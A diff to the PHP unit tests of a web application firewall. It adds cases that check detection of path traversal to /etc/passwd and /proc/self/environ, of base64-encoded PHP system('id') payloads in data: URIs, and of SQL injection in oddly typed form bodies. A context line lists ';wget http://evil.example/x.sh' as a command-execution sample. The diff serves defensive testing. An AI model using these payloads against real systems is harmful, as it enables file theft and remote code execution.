@@ -29,6 +29,11 @@ final class RulesTest extends TestCase
             ['../../../../etc/passwd', 'lfi'],
             ['..\\..\\windows\\win.ini', 'lfi'],
             ['../.env', 'lfi'],
+            ['/etc//passwd', 'lfi'],
+            ['/etc/./passwd', 'lfi'],
+            ['/proc//self/environ', 'lfi'],
+            ['..//..//config', 'lfi'],
+            ['data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOw==', 'lfi'],
             ['php://filter/convert.base64-encode/resource=index.php', 'lfi'],
             ['<?php system("id"); ?>', 'rce'],
             [';wget http://evil.example/x.sh', 'rce'],
@@ -130,13 +135,13 @@ final class RulesTest extends TestCase
         return (new Firewall($this->config()))->inspect(self::request($method, '/save', $form));
     }
 
-    private static function send(string $body, string $type, string $method = 'POST'): Request
+    private static function send(string $body, string $type, string $method = 'POST', bool $anyForm = false): Request
     {
         $request = self::request($method, '/save');
         $stream = fopen('php://temp', 'r+b');
         fwrite($stream, $body);
         rewind($stream);
-        $request->read($stream, $type);
+        $request->read($stream, $type, $anyForm);
 
         return $request;
     }
@@ -144,7 +149,7 @@ final class RulesTest extends TestCase
     public function test_no_text_keeps_the_rules_busy(): void
     {
         $starts = ["'or", "'or ", "' ", 'or 1=', 'union ', 'sleep(1', 'concat(', '; ', ';insert into a ', ';update a set b ', '< ', '<a ', '<a onload ',
-            'javascript:a ', '../', '../a', '/etc', '` ', 'O:1:"a', '/*', '/* ', '/phpunit/', '/phpunit/a/', 'document ', 'eval( '];
+            'javascript:a ', '../', '../a', '/etc', '/etc/', '..//', '/./', 'etc/./', '` ', 'O:1:"a', '/*', '/* ', '/phpunit/', '/phpunit/a/', 'document ', 'eval( '];
         $rules = array_merge(Rules::parameters(), Rules::paths(), Rules::agents());
         $began = microtime(true);
         $size = 65536;
@@ -185,7 +190,7 @@ final class RulesTest extends TestCase
         $hit = $this->inspect($large);
         $this->assertSame([Rules::LIMIT, 'form:a', true], [$hit['id'], $hit['location'], $hit['refuse']]);
         $this->assertFalse((new Firewall($this->config(['firewall' => ['mode' => 'log']])))->inspect(self::request('POST', '/', $large))['refuse']);
-        $this->assertSame(Rules::LIMIT, $this->inspect(array_fill(0, 11000, "it's"))['id']);
+        $this->assertSame(Rules::LIMIT, $this->inspect(array_fill(0, 50001, "it's"))['id']);
 
         $towerhound = $this->towerhound();
         $this->assertSame(413, $towerhound->check(self::request('POST', '/', $large))->status);
@@ -195,7 +200,8 @@ final class RulesTest extends TestCase
         $file = base64_encode(random_bytes(3000000));
         $this->assertNull($this->inspect(['a' => $file, 'b' => 'data:image/png;base64,'.$file]));
         $this->assertNull($this->inspect(['html' => '<p>It\'s me:</p><img src="data:image/png;base64,'.$file.'">']));
-        $this->assertNull($this->inspect(array_fill(0, 50000, 'plain')));
+        $this->assertNull($this->inspect(array_fill(0, 300000, 'plain')));
+        $this->assertNull($this->inspect(array_fill(0, 24000, ['name' => 'An ordinary product', 'price' => '12.50'])));
     }
 
     public function test_a_pattern_that_gives_up_has_not_found_nothing(): void
@@ -236,6 +242,41 @@ final class RulesTest extends TestCase
     {
         $request = self::send('a=1&b='.rawurlencode("1' UNION SELECT 1"), 'application/x-www-form-urlencoded', 'PUT');
         $this->assertSame('form:b', (new Firewall($this->config()))->inspect($request)['location']);
+    }
+
+    public function test_a_form_of_another_type(): void
+    {
+        $attack = 'x=1&id='.rawurlencode("1' UNION SELECT 1");
+
+        foreach (['text/plain', '', 'image/png', 'multipart/form-data; boundary=x'] as $type) {
+            foreach (['PUT', 'POST'] as $method) {
+                $this->assertSame('form:id', (new Firewall($this->config()))->inspect(self::send($attack, $type, $method, true))['location'], $type);
+                // Laravel does not take it for a form.
+                $this->assertNull((new Firewall($this->config()))->inspect(self::send($attack, $type, $method, false)));
+            }
+        }
+
+        $this->assertSame('form:id', (new Firewall($this->config()))->inspect(self::send('["'.$attack, 'text/plain', 'PUT', true))['location']);
+
+        // A large file is not refused, but what was not looked at is noted.
+        $file = random_bytes(9000000);
+        $file[0] = 'x';
+        $hit = (new Firewall($this->config()))->inspect(self::send($file, 'application/octet-stream', 'PUT', true));
+        $this->assertSame([Rules::LIMIT, 'body', false], [$hit['id'], $hit['location'], $hit['refuse']]);
+        $this->assertNull((new Firewall($this->config()))->inspect(self::send(substr($file, 0, 3000000), 'application/octet-stream', 'PUT', true)));
+        $this->assertTrue((new Firewall($this->config()))->inspect(self::send($file, 'application/x-www-form-urlencoded', 'PUT', true))['refuse']);
+    }
+
+    public function test_code_in_an_encoded_file(): void
+    {
+        $code = base64_encode(" <?php system('id');");
+
+        foreach (['data://text/plain;base64,'.$code, 'data://image/png;base64,'.$code, 'data:text/plain;base64,'.$code, 'data:image/png;base64,'.$code, 'data:image/png;base64,'.base64_encode('<?=`id`;')] as $value) {
+            $this->assertNotNull($this->inspect(['page' => $value]), $value);
+        }
+
+        $picture = base64_encode(random_bytes(200000).' <?= ');
+        $this->assertNull($this->inspect(['a' => 'data:image/png;base64,'.$picture, 'b' => 'data:image/svg+xml;base64,'.base64_encode('<?xml version="1.0"?><svg/>')]));
     }
 
     public function test_which_fields_hold_a_secret(): void
